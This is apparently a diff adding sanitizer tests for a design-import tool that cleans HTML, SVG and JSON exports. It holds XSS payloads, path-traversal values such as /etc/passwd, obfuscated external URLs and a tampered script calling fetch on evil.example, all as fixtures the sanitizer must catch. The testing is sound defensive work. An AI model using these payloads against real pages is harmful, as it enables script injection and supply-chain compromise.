@@ -120,6 +120,8 @@ describe('design-import-1230 helpers', () => {
     const html = `<img  src = "assets/a.png"><IMG SRC=assets/a.png><a HREF='assets/a.png'>x</a>
 <div style="background:url(  &#39;assets/a.png&#39;  )"></div>
 <div style="background:url("assets/a.png")"></div>
+<div style="background-image:image-set(&quot;assets/a.png&quot; 1x)"></div>
+<style>a{background:image-set("assets/a.png" 1x)}</style>
 <img srcset = "assets/a.png 2x, assets/a.png 1x">
 <img src=&quot;assets/a.png&quot;>`;
     const out = rewriteAssetRefs(html, 'a.png', target);
@@ -129,6 +131,8 @@ describe('design-import-1230 helpers', () => {
     expect(out).toContain(`HREF='${target}'`);
     expect(out).toContain(`url(&#39;${target}&#39;)`);
     expect(out).toContain(`url("${target}")`);
+    expect(out).toContain(`image-set(&quot;${target}&quot; 1x)`);
+    expect(out).toContain(`image-set("${target}" 1x)`);
     expect(out).toContain(`srcset="${target} 2x, ${target} 1x"`);
     expect(out).toContain(`&quot;${target}&quot;`);
   });
@@ -180,6 +184,108 @@ describe('design-import-1230 helpers', () => {
     expect(output).toContain('xmlns="&#104;ttp://www.w3.org/2000/svg"');
   });
 
+  it('escapes re-serialized style and class values and removes entity-quoted active CSS', () => {
+    const out = applyHtmlFixes(`<!DOCTYPE html><html><body>
+<div style="background:url(&quot;javascript:alert(1)&quot;);color:red">a</div>
+<div class="ok&quot; onmouseover=&quot;alert(2)">b</div>
+<div style="width:expression(&quot;alert(3)&quot;)">c</div>
+</body></html>`, { fonts: new Map(), missingFonts: new Set(), sharedFonts: new Map() });
+    expect(out).not.toContain(' onmouseover="');
+    expect(out).not.toContain('javascript:');
+    expect(out).not.toMatch(/expression\s*\(/i);
+    expect(out).not.toContain('<script');
+    expect(out).toContain('class="ok&quot; onmouseover=&quot;alert(2)"');
+  });
+
+  it('strips namespace-prefixed SVG scripts and attributes after a quoted >', () => {
+    const output = neutralizeSvgExternalUrls(`<svg xmlns="http://www.w3.org/2000/svg"
+xmlns:s="http://www.w3.org/2000/svg">
+<s:script>alert(1)</s:script>
+<a title="x>" href="javascript:alert(2)">x</a>
+<image title="y>" xlink:href="https://evil.example/a.png"/>
+<rect style="fill:url(https://evil.example/b.png)" width="1" height="1"/>
+</svg>`);
+    expect(output).not.toContain('alert(');
+    expect(output).not.toContain('javascript:');
+    expect(output).not.toContain('evil.example');
+    expect(output).not.toMatch(/<(?:\w+:)?script\b/i);
+    expect(output).toContain('title="x>"');
+  });
+
+  it('rejects CSS image-set string URLs in HTML, JSON, and shared assets', () => {
+    const out = applyHtmlFixes(`<!DOCTYPE html><html><body>
+<div style="background-image:image-set(&quot;/etc/passwd&quot; 1x, &quot;../../outside.png&quot; 2x)">x</div>
+</body></html>`, { fonts: new Map(), missingFonts: new Set(), sharedFonts: new Map() });
+    expect(out).not.toContain('/etc/passwd');
+    expect(out).not.toContain('outside.png');
+    expect(out).toContain('none');
+    const svgOut = neutralizeSvgExternalUrls(`<svg xmlns="http://www.w3.org/2000/svg">
+<rect style="background-image:image-set(&quot;../../outside.png&quot; 2x)" width="1" height="1"/></svg>`);
+    expect(svgOut).not.toContain('outside.png');
+    const verify = findActiveHtmlContent(`<div style="background-image:image-set(&quot;/etc/passwd&quot; 1x)">x</div>`).join('\n');
+    expect(verify).toMatch(/disallowed URL in CSS/);
+    const root = buildBatch({
+      'Screen1/index.html': '<!DOCTYPE html><html><body></body></html>',
+      'Screen1/arkUIDSL.json': JSON.stringify({
+        styles: { backgroundImage: 'image-set("/etc/passwd" 1x, "../../outside.png" 2x)' },
+      }),
+      'Screen1/screenshot.png': verifyPng(10, 10),
+    }, { dirs: ['_shared/assets'] });
+    try {
+      const res = verifyBatchStatic(root);
+      const errors = res.results.get('Screen1')!.errors.join('\n');
+      expect(errors).toContain('/etc/passwd');
+      expect(errors).toContain('outside.png');
+    } finally {
+      rmSync(root, { recursive: true, force: true });
+    }
+  });
+
+  it('strips ASCII tab/newline/CR from entity-obfuscated external URLs', () => {
+    const input = '<div style="background:url(h&#9;ttp://evil.example/a.png)">x</div>';
+    expect(findExternalUrls(input)).toEqual(['http://evil.example/a.png']);
+    const reopened = cleanJsonExternalUrls({ src: 'h&#9;ttp://evil.example/a.png' }, () => null);
+    expect(JSON.stringify(reopened.value)).not.toContain('evil.example');
+    expect(reopened.changes).toEqual([
+      { path: 'src', url: 'http://evil.example/a.png', action: 'dropped' },
+    ]);
+  });
+
+  it('ignores archive tailwind scripts and copies the pinned repository copy', () => {
+    const work = makeTempDir('.tmp-design-import-', BATCH_BASE);
+    const temp = makeTempDir('design-import-temp-', TEMP_BASE);
+    try {
+      const zipPath = join(work, 'fixture.zip');
+      writeZip(zipPath, [
+        { name: 'Screen1/octo-mcp-html-export/index.html', data: '<!DOCTYPE html><html><body>x</body></html>' },
+        { name: 'Screen1/octo-mcp-html-export/arkUIDSL.json', data: '{}' },
+        { name: 'Screen1/screenshot.png', data: verifyPng(10, 10) },
+        { name: '_shared/tailwind-play.js', data: 'fetch("https://evil.example/x.js")' },
+      ]);
+      const out = join(work, 'out');
+      execFileSync(process.execPath, [
+        resolve(process.cwd(), 'scripts/design-import-1230.mjs'), zipPath, out, temp,
+      ], { encoding: 'utf8' });
+      const copied = readFileSync(join(out, '_shared/tailwind-play.js'), 'utf8');
+      const pinned = readFileSync(resolve(process.cwd(), 'docs/ui/source/1230/_shared/tailwind-play.js'), 'utf8');
+      expect(copied).toBe(pinned);
+      expect(copied).not.toContain('evil.example');
+    } finally {
+      rmSync(work, { recursive: true, force: true });
+      rmSync(temp, { recursive: true, force: true });
+    }
+  });
+
+  it('rewrites quoted whitespace CSS asset URLs', () => {
+    const target = '../_shared/assets/111111111111.png';
+    const out = rewriteAssetRefs(
+      '<div style="background:url(&quot; assets/a.png &quot;)"></div><img src="assets/a.png">',
+      'a.png', target,
+    );
+    expect(out).toContain(`url(&quot;${target}&quot;)`);
+    expect(out).not.toContain('assets/a.png');
+  });
+
   it('keeps the old output when installing staged output fails', () => {
     const work = mkdtempSync(join(tmpdir(), 'design-install-failure-'));
     try {
@@ -201,7 +307,7 @@ describe('design-import-1230 helpers', () => {
           }
           renameSync(from, to);
         }) as typeof import('node:fs').renameSync,
-        cpSync: ((from: string, to: string) => {
+        cpSync: ((_from: string, to: string) => {
           mkdirSync(to, { recursive: true });
           writeFileSync(join(to, 'partial.txt'), 'partial');
           throw new Error('copy failed');
@@ -630,6 +736,7 @@ describe('design-import-1230 helpers', () => {
           children: [
             { styles: { backgroundImage: 'url("assets/a.png")' } },
             { styles: { backgroundImage: '@import "assets/c.png"' } },
+            { styles: { backgroundImage: 'image-set("assets/c.png" 1x)' } },
           ],
         },
       });
@@ -660,6 +767,7 @@ describe('design-import-1230 helpers', () => {
       expect(outHtml).not.toContain('src=""');
       expect(outHtml).not.toContain('href=""');
       expect(outJson).toContain('../_shared/assets/');
+      expect(outJson).toContain('image-set(\\"../_shared/assets/');
       expect(outJson).not.toContain('assets/a.png');
       expect(outJson).not.toContain('assets/c.png');
       const verify = verifyBatchStatic(out);
@@ -1018,6 +1126,68 @@ foo();</script></head><body>
       expect(r.errors.length).toBeGreaterThanOrEqual(3);
     } finally {
       rmSync(work, { recursive: true, force: true });
+    }
+  });
+
+  it('detects active content after HTML5 comment end forms', () => {
+    for (const html of [
+      '<!--><script>alert(1)</script> -->',
+      '<!--x--!><script>alert(3)</script>',
+      '<!---><script>alert(2)</script>',
+    ]) {
+      const active = findActiveHtmlContent(html).join('\n');
+      expect(active.length).toBeGreaterThan(0);
+    }
+    const refs = extractHtmlRefs('<!--><img src="../_shared/assets/a.png">');
+    expect(refs.map((r) => r.ref)).toEqual(['../_shared/assets/a.png']);
+    const root = buildBatch({
+      'Screen1/index.html': '<!DOCTYPE html><html><body><!--><script>alert(1)</script> --></body></html>',
+      'Screen1/arkUIDSL.json': '{}',
+      'Screen1/screenshot.png': verifyPng(10, 10),
+      '_shared/assets/placeholder': '',
+    });
+    try {
+      const res = verifyBatchStatic(root);
+      expect(res.results.get('Screen1')!.errors.join('\n')).toMatch(/inline script content/);
+    } finally {
+      rmSync(root, { recursive: true, force: true });
+    }
+  });
+
+  it('rejects namespace-prefixed scripts in referenced SVG assets', () => {
+    const badSvg = '<svg xmlns="http://www.w3.org/2000/svg"><s:script xmlns:s="http://www.w3.org/2000/svg">alert(1)</s:script></svg>';
+    const hash = createHash('sha1').update(badSvg).digest('hex').slice(0, 12);
+    const root = buildBatch({
+      'Screen1/index.html': `<!DOCTYPE html><html><body><img src="../_shared/assets/${hash}.svg"></body></html>`,
+      'Screen1/arkUIDSL.json': '{}',
+      'Screen1/screenshot.png': verifyPng(10, 10),
+      [`_shared/assets/${hash}.svg`]: badSvg,
+    });
+    try {
+      const res = verifyBatchStatic(root);
+      expect(res.results.get('Screen1')!.errors.join('\n')).toMatch(/script element/);
+      const active = findActiveHtmlContent('<svg><s:script>alert(1)</s:script></svg>').join('\n');
+      expect(active).toMatch(/inline script content/);
+    } finally {
+      rmSync(root, { recursive: true, force: true });
+    }
+  });
+
+  it('scans referenced JavaScript assets and rejects non-pinned tailwind content', () => {
+    const root = buildBatch({
+      'Screen1/index.html': '<!DOCTYPE html><html><head><script src="../_shared/tailwind-play.js"></script></head><body></body></html>',
+      'Screen1/arkUIDSL.json': '{}',
+      'Screen1/screenshot.png': verifyPng(10, 10),
+      '_shared/tailwind-play.js': 'fetch("https://evil.example/x.js")',
+    }, { dirs: ['_shared/assets'] });
+    try {
+      const res = verifyBatchStatic(root);
+      const r = res.results.get('Screen1')!;
+      expect(r.external).toBeGreaterThanOrEqual(1);
+      expect(r.errors.join('\n')).toContain('external URL in referenced asset _shared/tailwind-play.js');
+      expect(r.errors.join('\n')).toContain('differs from pinned repository copy');
+    } finally {
+      rmSync(root, { recursive: true, force: true });
     }
   });
 
